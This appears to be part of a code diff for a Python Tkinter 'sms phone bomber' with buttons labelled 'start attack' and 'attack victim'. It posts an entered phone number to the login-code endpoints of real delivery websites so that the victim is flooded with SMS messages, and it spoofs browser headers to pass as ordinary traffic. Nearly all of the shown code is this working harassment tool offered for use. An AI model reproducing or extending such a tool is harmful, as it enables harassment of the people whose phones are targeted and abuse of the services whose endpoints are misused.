+            url  = "https://delivery.yokicafe.ru/api/auth/mobileId/start"
+
+            payload = {
+                "phone":phone
+
+            }
+
+            response = requests.post(url,headers=headers,json=payload,timeout=5)
+
+            if response.status_code == 200 :
+                output_text.insert(tk.END,f"success:{url}\n")
+            elif response.status_code == 201 :
+                output_text.insert(tk.END,f"success:{url}\n")
+            else: output_text.insert(tk.END,f"error:{response.status_code}\n")
+        except Exception as e:
+            output_text.insert(tk.END,f"unknown error:{e}\n")
+        try:
+            headers = {
+                    'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
+                    'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7',
+                    'Accept-Language': 'ru-RU,ru;q=0.9,en-US;q=0.8,en;q=0.7',
+                    'Accept-Encoding': 'gzip, deflate, br',
+                    'Connection': 'keep-alive',
+                    'Cache-Control': 'max-age=0',
+                    'Sec-Ch-Ua': '"Not_A Brand";v="8", "Chromium";v="120", "Google Chrome";v="120"',
+                    'Sec-Ch-Ua-Mobile': '?0',
+                    'Sec-Ch-Ua-Platform': '"Windows"',
+                    'Sec-Fetch-Dest': 'document',
+                    'Sec-Fetch-Mode': 'navigate',
+                    'Sec-Fetch-Site': 'none',
+                    'Sec-Fetch-User': '?1',
+                    'Upgrade-Insecure-Requests': '1',
+                    'Referer': 'https://www.google.com/',
+                    'DNT': '1',
+            }
+            url  = "https://miskabowls.ru/api/auth/mobileId/start"
+
+            payload = {
+                "phone":phone
+
+            }
+
+            response = requests.post(url,headers=headers,json=payload,timeout=5)
+
+            if response.status_code == 200 :
+                output_text.insert(tk.END,f"success:{url}\n")
+            elif response.status_code == 201 :
+                output_text.insert(tk.END,f"success:{url}\n")
+            else: output_text.insert(tk.END,f"error:{response.status_code}\n")
+        except Exception as e:
+            output_text.insert(tk.END,f"unknown error:{e}\n")
+        info.destroy()
+        info = tk.Label(bomber,wraplength=300,foreground="white",font=('Segoe UI', 8,"bold"),background="black",text="Done")
+        info.place(x=275,y=59)
+   
+
+    send_button = tk.Button(bomber,text="start attack",fg="white",bg="black",command=attack)#КОМАНДА ЗДЕСЬ
+    send_button.place(x=10,y=58)
+
+    enter_num = tk.Entry(bomber,width=30,bg="black",fg="white",insertbackground="white")
+    enter_num.place(x=90,y=60)
+
+    inf_label = ttk.Label(bomber,wraplength=300,foreground="white",font=('Segoe UI', 8,"bold"),background="black",text="sms phone bomber.")
+    inf_label.place(x=20,y=20)
+    inf_label2 = ttk.Label(bomber,wraplength=300,foreground="white",font=('Segoe UI', 8,"bold"),background="black",text="phone enter example : 79999999999")
+    inf_label2.place(x=20,y=90)
+
+    output_text = scrolledtext.ScrolledText(bomber, wrap=tk.WORD, 
+                                                    width=39, height=7, 
+                                                    font=("Courier", 10))
+
+    output_text.place(x=20,y=120) 
 
     def on_child_close():
         attack_button.config(state='normal')
         am.destroy()
-        
-
     am.protocol("WM_DELETE_WINDOW", on_child_close)
     #root.bind("<Destroy>", lambda e: attack_button.config(state='normal'))
-
-
-
 
 attack_button = tk.Button(root,text="attack victim",padx=20,pady=5,fg="black",bg="gray",command=attack_menu,font=('Segoe UI', 8,"bold"))#----------------------------------------- 2nd main menu
 attack_button.place(x=155,y=40)
 
-
-
 root.mainloop()
+
